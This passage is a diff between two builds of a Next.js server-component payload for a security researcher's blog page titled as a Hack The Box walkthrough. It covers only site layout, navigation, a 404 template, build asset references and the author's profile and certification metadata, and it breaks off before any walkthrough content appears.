@@ -1,80 +1,84 @@
 1:"$Sreact.fragment"
-2:"static/chunks/app/layout-4a0886056ab871a0.js"
-3:I[1457,["177","$2"],"RouteTransition"]
-4:I[7787,["177","$2"],"MotionDirector"]
-5:I[9255,["177","$2"],"default"]
-6:I[7121,[],""]
-7:I[4581,[],""]
-8:"static/chunks/500-fc3b64d9ff4a32a7.js"
-9:"static/chunks/app/writing/%5Bslug%5D/page-e25781ce782603f2.js"
-a:I[8500,["500","$8","851","$9"],""]
-b:"MobileNavigation"
-c:I[7549,["500","$8","851","$9"],"$b"]
+2:"static/chunks/756-2961afd2408d2d90.js"
+3:"static/chunks/app/writing/%5Bslug%5D/page-2e96565c57eeecec.js"
+4:I[1869,["756","$2","851","$3"],"Optional"]
+5:"static/chunks/app/layout-bdc52d26886548f5.js"
+6:I[148,["177","$5"],"RouteTransition"]
+7:I[7787,["177","$5"],"MotionDirector"]
+8:I[8230,["177","$5"],"default"]
+9:I[7121,[],""]
+a:"static/chunks/app/error-7cc977d0c0a2cec7.js"
+b:I[7460,["39","$a"],"default"]
+c:I[4581,[],""]
+d:I[1704,["756","$2","851","$3"],"SiteLink"]
+e:"MobileNavigation"
+f:I[7549,["756","$2","851","$3"],"$e"]
 1e:I[7123,[],"default",1]
-:HL["/_next/static/css/29aaf26aeca5b105.css","style"]
-:HL["/_next/static/css/e41a53810bf6bdce.css","style"]
-:HL["/fonts/instrument-serif-400.woff2","font",{"crossOrigin":"","type":"font/woff2"}]
-:HL["/fonts/plex-sans-400.woff2","font",{"crossOrigin":"","type":"font/woff2"}]
-:HL["/fonts/plex-mono-600.woff2","font",{"crossOrigin":"","type":"font/woff2"}]
+:HL["/_next/static/css/61bb4af94f59e88e.css","style"]
+:HL["/_next/static/css/096f4e30bf4f349c.css","style"]
+:HL["/fonts/space-grotesk-critical.woff2","font",{"crossOrigin":"","type":"font/woff2"}]
+:HL["/fonts/plex-sans-400-critical.woff2","font",{"crossOrigin":"","type":"font/woff2"}]
+:HL["/fonts/plex-sans-600-critical.woff2","font",{"crossOrigin":"","type":"font/woff2"}]
+:HL["/fonts/plex-mono-400-critical.woff2","font",{"crossOrigin":"","type":"font/woff2"}]
+:HL["/fonts/plex-mono-600-critical.woff2","font",{"crossOrigin":"","type":"font/woff2"}]
+:HL["/fonts/plex-mono-700-critical.woff2","font",{"crossOrigin":"","type":"font/woff2"}]
 18:X
 1b:[["children",{"s":"__PAGE__","h":512,"d":{"r":"$L1c","p":false,"v":null}}]]
 19:[["children",{"s":{"n":"slug","t":"d","k":"hackthebox-retired-walkthrough","s":[]},"h":66048,"d":{"r":"$L1a","p":false,"v":"$18"},"c":"$Q1b"}]]
 16:[["children",{"s":"writing","h":131584,"d":{"r":"$L17","p":false,"v":"$18"},"c":"$Q19"}]]
-0:{"P":null,"c":["","writing","hackthebox-retired-walkthrough",""],"q":"","i":false,"t":{"t":{"s":"","h":131600,"d":{"r":["$","$1","c",{"children":[[["$","link","0",{"rel":"stylesheet","href":"/_next/static/css/29aaf26aeca5b105.css","precedence":"next","crossOrigin":"$undefined","nonce":"$undefined"}]],["$","html",null,{"lang":"en","data-theme":"cyberpunk","children":[["$","head",null,{"children":["$","link",null,{"rel":"alternate","type":"application/rss+xml","href":"/feed.xml","title":"CyberKareem security writing"}]}],["$","body",null,{"children":[["$","a",null,{"className":"skip-link","href":"#main-content","children":"Skip to content"}],["$","$L3",null,{}],["$","$L4",null,{}],["$","div",null,{"aria-hidden":"true","className":"cosmic-field","data-cosmic-field":"","children":["$","div",null,{"className":"cosmic-field__plate"}]}],["$","$L5",null,{}],["$","div",null,{"className":"site-world","children":["$","$L6",null,{"parallelRouterKey":"children","error":"$undefined","errorStyles":"$undefined","errorScripts":"$undefined","template":["$","$L7",null,{}],"templateStyles":"$undefined","templateScripts":"$undefined","notFound":[[["$","header",null,{"className":"site-header","children":["$","div",null,{"className":"shell header-inner","children":[["$","$La",null,{"className":"brand","href":"/","aria-label":"CyberKareem home","prefetch":false,"children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","nav",null,{"className":"desktop-nav","aria-label":"Primary navigation","children":[["$","$La","/projects",{"href":"/projects","prefetch":false,"aria-current":"$undefined","children":"Projects"}],["$","$La","/research",{"href":"/research","prefetch":false,"aria-current":"$undefined","children":"Research"}],["$","$La","/writing",{"href":"/writing","prefetch":false,"aria-current":"$undefined","children":"Writing"}],["$","$La","/services",{"href":"/services","prefetch":false,"aria-current":"$undefined","children":"Services"}]]}],["$","a",null,{"className":"header-social","href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noopener noreferrer","children":["LinkedIn ",["$","span",null,{"aria-hidden":"true","children":"↗"}]]}],["$","$La",null,{"className":"utility-link","href":"/contact#professional-enquiries","prefetch":false,"aria-current":"$undefined","children":["Contact ",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$Lc",null,{"items":[{"label":"Projects","href":"/projects"},{"label":"Research","href":"/research"},{"label":"Writing","href":"/writing"},{"label":"Services","href":"/services"},{"label":"Contact","href":"/contact"},{"label":"LinkedIn","href":"https://www.linkedin.com/in/cyberkareem/"}],"activePath":"$undefined"}]]}]}],["$","main",null,{"id":"main-content","tabIndex":-1,"className":"subpage-main","children":["$","section",null,{"className":"page-hero page-hero-simple shell","data-route-code":"~/404","aria-labelledby":"not-found-title","children":[["$","p",null,{"className":"page-eyebrow","children":"404"}],["$","h1",null,{"id":"not-found-title","children":["This page could not be ",["$","em",null,{"children":"found."}]]}],["$","div",null,{"className":"page-intro-grid","children":[["$","div",null,{"className":"page-intro-copy","children":[["$","p",null,{"children":"The address may have changed, or the page may no longer be public. The research ledger and writing remain available from their permanent indexes."}],["$","div",null,{"className":"page-actions","children":[["$","$La",null,{"className":"button button-primary","href":"/","children":["Return home ",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$La",null,{"className":"button button-secondary","href":"/writing","children":"Browse writing"}]]}]]}],["$","nav",null,{"className":"not-found-links","aria-label":"Useful pages","children":[["$","$La",null,{"href":"/research","children":"Research"}],["$","$La",null,{"href":"/projects","children":"Projects"}],["$","$La",null,{"href":"/contact","children":"Contact"}]]}]]}]]}]}],["$","footer",null,{"className":"site-footer","children":[["$","div",null,{"className":"shell footer-main","children":[["$","div",null,{"children":[["$","$La",null,{"className":"brand footer-brand","href":"/","prefetch":false,"children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":["$Ld","$Le"]}]}],"$Lf"]}],"$L10","$L11"]}],"$L12"]}],"$L13"]}]],[]],"forbidden":"$undefined","unauthorized":"$undefined"}]}],"$L14","$L15"]}]]}]]}],"p":false,"v":null},"c":"$Q16"},"h":{"r":"$L1d","p":false,"v":null}},"m":"$undefined","G":["$1e",[]],"S":true,"r":"$undefined","s":"$undefined","a":"$undefined","l":"$undefined","p":"$undefined","d":"$undefined","b":"ddC_RcSmY2laJBHPkFOkc"}
-1f:I[1612,["177","$2"],"default"]
+0:{"P":null,"c":["","writing","hackthebox-retired-walkthrough",""],"q":"","i":false,"t":{"t":{"s":"","h":131600,"d":{"r":["$","$1","c",{"children":[[["$","link","0",{"rel":"stylesheet","href":"/_next/static/css/61bb4af94f59e88e.css","precedence":"next","crossOrigin":"$undefined","nonce":"$undefined"}]],["$","html",null,{"lang":"en","data-theme":"cyberpunk","children":[["$","head",null,{"children":[["$","link",null,{"rel":"alternate","type":"application/rss+xml","href":"/feed.xml","title":"CyberKareem security writing"}],["$","script",null,{"dangerouslySetInnerHTML":{"__html":"if(location.pathname.includes(\"//\"))location.replace(location.pathname.replace(/\\/+/g,\"/\")+location.search+location.hash);try{if(localStorage.getItem(\"cyberkareem-motion\")===\"off\")document.documentElement.dataset.motionMode=\"static\"}catch{};window.loadedPath=location.pathname;{let until=0;const after=(type,ms)=>addEventListener(type,({deltaX,deltaY})=>{if(!(Math.abs(deltaX)>Math.abs(deltaY)))until=performance.now()+ms},{passive:true,capture:true});after(\"wheel\",300);after(\"keydown\",300);after(\"pointerdown\",1/0);after(\"pointerup\",300);after(\"pointercancel\",300);addEventListener(\"scroll\",()=>{if(performance.now()<until)window.isScrolledByReader=true},{passive:true})}"}}]]}],["$","body",null,{"children":[["$","a",null,{"className":"skip-link","href":"#main-content","children":"Skip to content"}],["$","$L4",null,{"children":["$","$L6",null,{}]}],["$","$L4",null,{"children":["$","$L7",null,{}]}],["$","div",null,{"aria-hidden":"true","className":"cosmic-field","data-cosmic-field":"","children":["$","div",null,{"className":"cosmic-field__plate"}]}],["$","$L4",null,{"children":["$","$L8",null,{"tickerFacts":["0101 01001101","BAZARR :: CRITICAL 10.0","52 ASSIGNED CVES","55 PUBLISHED FINDINGS","HTB:GRANDMASTER","OSWE OSEP OSCP+ CWEE CISSP","PROOF OVER THEORY","0x8942F6","NET:SECURE","UPTIME 7D:14H:22M","FIND.PROVE.FIX","SCN_0049"]}]}],["$","div",null,{"className":"site-world","children":["$","$L9",null,{"parallelRouterKey":"children","error":"$b","errorStyles":[],"errorScripts":null,"template":["$","$Lc",null,{}],"templateStyles":"$undefined","templateScripts":"$undefined","notFound":[[["$","header",null,{"className":"site-header","children":[["$","div",null,{"className":"shell header-inner","children":[["$","$Ld",null,{"className":"brand","href":"/","aria-label":"CyberKareem home","children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","nav",null,{"className":"desktop-nav","aria-label":"Primary navigation","children":[["$","$Ld","/projects",{"href":"/projects","aria-current":"$undefined","children":"Projects"}],["$","$Ld","/research",{"href":"/research","aria-current":"$undefined","children":"Research"}],["$","$Ld","/writing",{"href":"/writing","aria-current":"$undefined","children":"Writing"}],["$","$Ld","/services",{"href":"/services","aria-current":"$undefined","children":"Services"}]]}],["$","a",null,{"className":"header-social","href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noopener noreferrer","children":["LinkedIn ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","$Ld",null,{"className":"utility-link","href":"/contact#professional-enquiries","aria-current":"$undefined","children":["Contact ",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$Lf",null,{"items":[{"label":"Projects","href":"/projects"},{"label":"Research","href":"/research"},{"label":"Writing","href":"/writing"},{"label":"Services","href":"/services"},{"label":"Contact","href":"/contact"},{"label":"LinkedIn","href":"https://www.linkedin.com/in/cyberkareem/"}],"activePath":"$undefined"}]]}],"$undefined"]}],["$","main",null,{"id":"main-content","tabIndex":-1,"className":"subpage-main","children":["$","section",null,{"className":"page-hero page-hero-simple shell","data-route-code":"~/404","aria-labelledby":"not-found-title","children":["$L10","$L11","$L12"]}]}],"$L13"],[]],"forbidden":"$undefined","unauthorized":"$undefined"}]}],"$L14","$L15"]}]]}]]}],"p":false,"v":null},"c":"$Q16"},"h":{"r":"$L1d","p":false,"v":null}},"m":"$undefined","G":["$1e",[]],"S":true,"r":"$undefined","s":"$undefined","a":"$undefined","l":"$undefined","p":"$undefined","d":"$undefined","b":"NKzrcSzNK4fmrwwktyfg-"}
+1f:I[405,["177","$5"],"default"]
 22:I[484,[],"OutletBoundary"]
 23:"$Sreact.suspense"
 25:"ViewportBoundary"
 26:I[484,[],"$25"]
 28:"MetadataBoundary"
 29:I[484,[],"$28"]
-d:["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}]
-e:["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]
-f:["$","span",null,{"children":"CyberKareem"}]
-10:["$","p",null,{"children":"Abdullah Kareem · Penetration Tester · Security Researcher"}]
-11:["$","a",null,{"className":"footer-email","href":"mailto:info@cyberkareem.com","children":"info@cyberkareem.com"}]
-12:["$","div",null,{"className":"footer-link-groups","children":[["$","nav",null,{"className":"footer-site-nav","aria-label":"Site pages","children":[["$","$La","Projects",{"href":"/projects","prefetch":false,"children":"Projects"}],["$","$La","Research",{"href":"/research","prefetch":false,"children":"Research"}],["$","$La","Writing",{"href":"/writing","prefetch":false,"children":"Writing"}],["$","$La","Services",{"href":"/services","prefetch":false,"children":"Services"}],["$","$La","Contact",{"href":"/contact","prefetch":false,"children":"Contact"}],["$","$La","Policies",{"href":"/policies","prefetch":false,"children":"Policies"}]]}],["$","nav",null,{"className":"social-links","aria-label":"Contact and public profiles","children":[["$","a","LinkedIn",{"href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noreferrer","children":["LinkedIn"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","GitHub",{"href":"https://github.com/CyberKareem","target":"_blank","rel":"noreferrer","children":["GitHub"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","X",{"href":"https://x.com/cyberkareem","target":"_blank","rel":"noreferrer","children":["X"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]
-13:["$","div",null,{"className":"shell footer-bottom","children":["$","span",null,{"children":"© 2026 Abdullah Kareem"}]}]
-14:["$","$L1f",null,{"facts":{"cveCount":52,"highSeverityCount":26,"targets":["vLLM","Jackson Databind","Parse Server","OpenProject","Grav","Infracost","Uyuni","Bazarr","Frigate"],"certs":["CISSP","OSCE3","OSCP+","PMP","eMAPT","HTB CPTS"],"certCount":17,"recordCount":27,"projects":[{"name":"kameHunt","repository":"CyberKareem/kameHunt"},{"name":"SurfaceLens","repository":"CyberKareem/surfacelens"},{"name":"seg-test","repository":"CyberKareem/seg-test"}],"writingCount":136,"email":"info@cyberkareem.com","linkedin":"linkedin.com/in/cyberkareem","github":"github.com/CyberKareem"}}]
-20:T8e4,{"@context":"https://schema.org","@graph":[{"@type":"Person","@id":"https://cyberkareem.com/#person","name":"Abdullah Kareem","alternateName":"CyberKareem","url":"https://cyberkareem.com","email":"mailto:info@cyberkareem.com","jobTitle":"Penetration Tester","description":"Penetration tester and security researcher working across applications, APIs, mobile, identity, infrastructure, scoped cloud review, and coordinated vulnerability disclosure, with assessed Solidity/EVM training supporting bounded smart-contract readiness reviews.","alumniOf":[{"@type":"CollegeOrUniversity","name":"University of Anbar"},{"@type":"CollegeOrUniversity","name":"University of the People"}],"knowsAbout":["Vulnerability research","Penetration testing","Responsible disclosure","Web application security","API security","Mobile application security","Cloud security review","AWS security assessment","Azure security assessment","Google Cloud security assessment","Infrastructure security","Active Directory security","Wireless security","Application security consulting","Smart contract security"],"hasCredential":[{"@type":"EducationalOccupationalCredential","name":"Smart Contract Hacking (Solidity/EVM)","credentialCategory":"Assessed specialist training","dateCreated":"2026-07-29","identifier":"4cabe4baa46be2df98f2b9d3bc644debc4902bef198193d054cef23b3b7ddad5","recognizedBy":{"@type":"Organization","name":"Blockchain Security Academy"},"url":"https://johnnytime.xyz/sch-certificate/?id=4cabe4baa46be2df98f2b9d3bc644debc4902bef198193d054cef23b3b7ddad5"}],"sameAs":["https://www.linkedin.com/in/cyberkareem/","https://github.com/CyberKareem","https://x.com/cyberkareem","https://linktr.ee/cyberkareem","https://portal.offsec.com/public-profile/b01cba5d-2f36-11f0-9794-0ad45fbd5c7b","https://app.hackthebox.com/public/users/349278","https://patchstack.com/database/researchers/0ed0bfc5-df23-4b72-b24a-d9d89d9f70d4","https://www.credential.net/profile/cyberkareem/wallet","https://www.credly.com/users/cyberkareem/badges","https://www.youtube.com/@cyberkareem","https://bugcrowd.com/h/cyberkareem"]},{"@type":"WebSite","@id":"https://cyberkareem.com/#website","url":"https://cyberkareem.com","name":"CyberKareem | Abdullah Kareem","publisher":{"@id":"https://cyberkareem.com/#person"}}]}15:["$","script",null,{"type":"application/ld+json","dangerouslySetInnerHTML":{"__html":"$20"}}]
-17:["$","$1","c",{"children":[null,["$","$L6",null,{"parallelRouterKey":"children","error":"$undefined","errorStyles":"$undefined","errorScripts":"$undefined","template":["$","$L7",null,{}],"templateStyles":"$undefined","templateScripts":"$undefined","notFound":"$undefined","forbidden":"$undefined","unauthorized":"$undefined"}]]}]
-1a:["$","$1","c",{"children":[null,["$","$L6",null,{"parallelRouterKey":"children","error":"$undefined","errorStyles":"$undefined","errorScripts":"$undefined","template":["$","$L7",null,{}],"templateStyles":"$undefined","templateScripts":"$undefined","notFound":"$undefined","forbidden":"$undefined","unauthorized":"$undefined"}]]}]
-1c:["$","$1","c",{"children":["$L21",[["$","link","0",{"rel":"stylesheet","href":"/_next/static/css/e41a53810bf6bdce.css","precedence":"next","crossOrigin":"$undefined","nonce":"$undefined"}]],["$","$L22",null,{"children":["$","$23",null,{"name":"Next.MetadataOutlet","children":"$@24"}]}]]}]
+10:["$","p",null,{"className":"page-eyebrow","children":"404"}]
+11:["$","h1",null,{"id":"not-found-title","children":["This page could not be ",["$","em",null,{"children":"found."}]]}]
+12:["$","div",null,{"className":"page-intro-grid","children":[["$","div",null,{"className":"page-intro-copy","children":[["$","p",null,{"children":"The address may have changed, or the page may no longer be public. The research ledger and writing remain available from their permanent indexes."}],["$","div",null,{"className":"page-actions","children":[["$","$Ld",null,{"className":"button button-primary","href":"/","children":["Return home ",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$Ld",null,{"className":"button button-secondary","href":"/writing","children":"Browse writing"}]]}]]}],["$","nav",null,{"className":"not-found-links","aria-label":"Useful pages","children":[["$","$Ld",null,{"href":"/research","children":"Research"}],["$","$Ld",null,{"href":"/projects","children":"Projects"}],["$","$Ld",null,{"href":"/contact","children":"Contact"}]]}]]}]
+13:["$","footer",null,{"className":"site-footer","children":[["$","div",null,{"className":"shell footer-main","children":[["$","div",null,{"children":[["$","$Ld",null,{"className":"brand footer-brand","href":"/","children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","p",null,{"children":"Abdullah Kareem · Penetration Tester · Security Researcher"}],["$","a",null,{"className":"footer-email","href":"mailto:info@cyberkareem.com","children":"info@cyberkareem.com"}]]}],["$","div",null,{"className":"footer-link-groups","children":[["$","nav",null,{"className":"footer-site-nav","aria-label":"Site pages","children":[["$","$Ld","Projects",{"href":"/projects","children":"Projects"}],["$","$Ld","Research",{"href":"/research","children":"Research"}],["$","$Ld","Writing",{"href":"/writing","children":"Writing"}],["$","$Ld","Services",{"href":"/services","children":"Services"}],["$","$Ld","Contact",{"href":"/contact","children":"Contact"}],["$","$Ld","Policies",{"href":"/policies","children":"Policies"}]]}],["$","nav",null,{"className":"social-links","aria-label":"Contact and public profiles","children":[["$","a","LinkedIn",{"href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noreferrer","children":["LinkedIn"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","GitHub",{"href":"https://github.com/CyberKareem","target":"_blank","rel":"noreferrer","children":["GitHub"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","X",{"href":"https://x.com/cyberkareem","target":"_blank","rel":"noreferrer","children":["X"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]]}],["$","div",null,{"className":"shell footer-bottom","children":["$","span",null,{"children":["© ",2026," Abdullah Kareem"]}]}]]}]
+14:["$","$L4",null,{"children":["$","$L1f",null,{"facts":{"cveCount":52,"highSeverityCount":26,"targets":["vLLM","Jackson Databind","Parse Server","OpenProject","Grav","Infracost","Uyuni","Bazarr","Frigate"],"certs":["CISSP","OSCE3","OSCP+","PMP","eMAPT","HTB CPTS"],"certCount":17,"recordCount":27,"projects":[{"name":"kameHunt","repository":"CyberKareem/kameHunt"},{"name":"SurfaceLens","repository":"CyberKareem/surfacelens"},{"name":"seg-test","repository":"CyberKareem/seg-test"}],"writingCount":229,"email":"info@cyberkareem.com","linkedin":"linkedin.com/in/cyberkareem","github":"github.com/CyberKareem"}}]}]
+20:T1048,{"@context":"https://schema.org","@graph":[{"@type":"Person","@id":"https://cyberkareem.com/#person","name":"Abdullah Kareem","alternateName":"CyberKareem","url":"https://cyberkareem.com","image":"https://cyberkareem.com/portrait-brutal.png","email":"mailto:info@cyberkareem.com","jobTitle":"Penetration Tester","description":"Penetration tester and security researcher working across applications, APIs, mobile, identity, infrastructure, scoped cloud review, and coordinated vulnerability disclosure, with assessed Solidity/EVM training supporting bounded smart-contract readiness reviews.","alumniOf":[{"@type":"CollegeOrUniversity","name":"University of Anbar"},{"@type":"CollegeOrUniversity","name":"University of the People"}],"knowsAbout":["Vulnerability research","Penetration testing","Responsible disclosure","Web application security","API security","Mobile application security","Cloud security review","AWS security assessment","Azure security assessment","Google Cloud security assessment","Infrastructure security","Active Directory security","Wireless security","Application security consulting","Smart contract security"],"hasCredential":[{"@type":"EducationalOccupationalCredential","name":"Certified Information Systems Security Professional","credentialCategory":"Professional certification","dateCreated":"2026-01-30","recognizedBy":{"@type":"Organization","name":"ISC2"},"url":"https://www.credly.com/badges/f7a6f0d8-ee40-49dc-a8c4-0ef788da9a8e"},{"@type":"EducationalOccupationalCredential","name":"OffSec Certified Expert 3","credentialCategory":"Professional certification","dateCreated":"2026-09-24","recognizedBy":{"@type":"Organization","name":"OffSec"},"url":"https://credentials.offsec.com/1dac1228-aac8-4db5-9282-d96069ad10ba"},{"@type":"EducationalOccupationalCredential","name":"OffSec Certified Professional+","credentialCategory":"Professional certification","dateCreated":"2026-03-31","recognizedBy":{"@type":"Organization","name":"OffSec"},"url":"https://www.credential.net/3c2c046d-5802-4c44-a64f-27d9be32aa69"},{"@type":"EducationalOccupationalCredential","name":"Project Management Professional","credentialCategory":"Professional certification","dateCreated":"2026-01-29","recognizedBy":{"@type":"Organization","name":"Project Management Institute"},"url":"https://www.credly.com/badges/35c52443-e09c-4869-a394-5b77143ba751"},{"@type":"EducationalOccupationalCredential","name":"Mobile Application Penetration Tester","credentialCategory":"Professional certification","dateCreated":"2026-03-22","recognizedBy":{"@type":"Organization","name":"INE Security"},"url":"https://www.credential.net/f4322c31-9e47-47be-b01e-8f51414cdf48"},{"@type":"EducationalOccupationalCredential","name":"Hack The Box Certified Penetration Testing Specialist","credentialCategory":"Professional certification","dateCreated":"2026-05-01","recognizedBy":{"@type":"Organization","name":"Hack The Box"},"url":"https://www.credly.com/badges/6f096342-0886-4b55-9f85-fd87ed22d741"},{"@type":"EducationalOccupationalCredential","name":"Smart Contract Hacking (Solidity/EVM)","credentialCategory":"Assessed specialist training","dateCreated":"2026-07-29","identifier":"4cabe4baa46be2df98f2b9d3bc644debc4902bef198193d054cef23b3b7ddad5","recognizedBy":{"@type":"Organization","name":"Blockchain Security Academy"},"url":"https://johnnytime.xyz/sch-certificate/?id=4cabe4baa46be2df98f2b9d3bc644debc4902bef198193d054cef23b3b7ddad5"}],"sameAs":["https://www.linkedin.com/in/cyberkareem/","https://github.com/CyberKareem","https://x.com/cyberkareem","https://linktr.ee/cyberkareem","https://portal.offsec.com/public-profile/b01cba5d-2f36-11f0-9794-0ad45fbd5c7b","https://app.hackthebox.com/public/users/349278","https://patchstack.com/database/researchers/0ed0bfc5-df23-4b72-b24a-d9d89d9f70d4","https://www.credential.net/profile/cyberkareem/wallet","https://www.credly.com/users/cyberkareem/badges","https://www.youtube.com/@cyberkareem","https://bugcrowd.com/h/cyberkareem"]},{"@type":"WebSite","@id":"https://cyberkareem.com/#website","url":"https://cyberkareem.com","name":"CyberKareem | Abdullah Kareem","publisher":{"@id":"https://cyberkareem.com/#person"}}]}15:["$","script",null,{"type":"application/ld+json","dangerouslySetInnerHTML":{"__html":"$20"}}]
+17:["$","$1","c",{"children":[null,["$","$L9",null,{"parallelRouterKey":"children","error":"$undefined","errorStyles":"$undefined","errorScripts":"$undefined","template":["$","$Lc",null,{}],"templateStyles":"$undefined","templateScripts":"$undefined","notFound":"$undefined","forbidden":"$undefined","unauthorized":"$undefined"}]]}]
+1a:["$","$1","c",{"children":[null,["$","$L9",null,{"parallelRouterKey":"children","error":"$undefined","errorStyles":"$undefined","errorScripts":"$undefined","template":["$","$Lc",null,{}],"templateStyles":"$undefined","templateScripts":"$undefined","notFound":"$undefined","forbidden":"$undefined","unauthorized":"$undefined"}]]}]
+1c:["$","$1","c",{"children":["$L21",[["$","link","0",{"rel":"stylesheet","href":"/_next/static/css/096f4e30bf4f349c.css","precedence":"next","crossOrigin":"$undefined","nonce":"$undefined"}]],["$","$L22",null,{"children":["$","$23",null,{"name":"Next.MetadataOutlet","children":"$@24"}]}]]}]
 1d:["$","$1","h",{"children":[null,["$","$L26",null,{"children":"$L27"}],["$","$L29",null,{"children":[["$","div",null,{"hidden":true,"children":["$","$23",null,{"name":"Next.Metadata","children":"$L2a"}]}],null]}],null]}]
-:HL["/writing/covers/hackthebox-retired-walkthrough.webp","image",{"fetchPriority":"high"}]
 18:C
-21:[["$","header",null,{"className":"site-header","children":["$","div",null,{"className":"shell header-inner","children":[["$","$La",null,{"className":"brand","href":"/","aria-label":"CyberKareem home","prefetch":false,"children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","nav",null,{"className":"desktop-nav","aria-label":"Primary navigation","children":[["$","$La","/projects",{"href":"/projects","prefetch":false,"aria-current":"$undefined","children":"Projects"}],["$","$La","/research",{"href":"/research","prefetch":false,"aria-current":"$undefined","children":"Research"}],["$","$La","/writing",{"href":"/writing","prefetch":false,"aria-current":"page","children":"Writing"}],["$","$La","/services",{"href":"/services","prefetch":false,"aria-current":"$undefined","children":"Services"}]]}],["$","a",null,{"className":"header-social","href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noopener noreferrer","children":["LinkedIn ",["$","span",null,{"aria-hidden":"true","children":"↗"}]]}],["$","$La",null,{"className":"utility-link","href":"/contact#professional-enquiries","prefetch":false,"aria-current":"$undefined","children":["Contact ",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$Lc",null,{"items":["$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:props:children:4:props:items:0","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:props:children:4:props:items:1","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:props:children:4:props:items:2","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:props:children:4:props:items:3","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:props:children:4:props:items:4","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:props:children:4:props:items:5"],"activePath":"/writing"}]]}]}],["$","main",null,{"id":"m